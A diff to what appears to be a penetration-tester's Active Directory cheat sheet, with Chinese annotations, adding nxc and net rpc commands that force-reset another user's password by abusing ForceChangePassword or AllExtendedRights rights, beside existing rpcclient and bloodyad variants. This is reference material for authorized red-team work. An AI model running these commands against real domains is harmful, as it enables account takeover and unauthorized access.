@@ -2233,6 +2233,8 @@ WHERE TABLE_TYPE = 'BASE TABLE';
  	-ForceChangePassword
 rpcclient -U '$DOMAIN/$USER%PASS' $IP -c 'setuserinfo2 $TUSER 23 "NewPass123!"'
 bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set password $TUSER 'NewPass123!'
+nxc smb "$IP" -u "$USER" -p "$PASS" -M change-password -o USER="$TUSER" NEWPASS=NewPass123!
+net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DOMAIN"
 
 02! AllExtendedRights | 包含ForceChangePassword，可重置用户密码
 bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set password $TUSER 'NewPass@123'
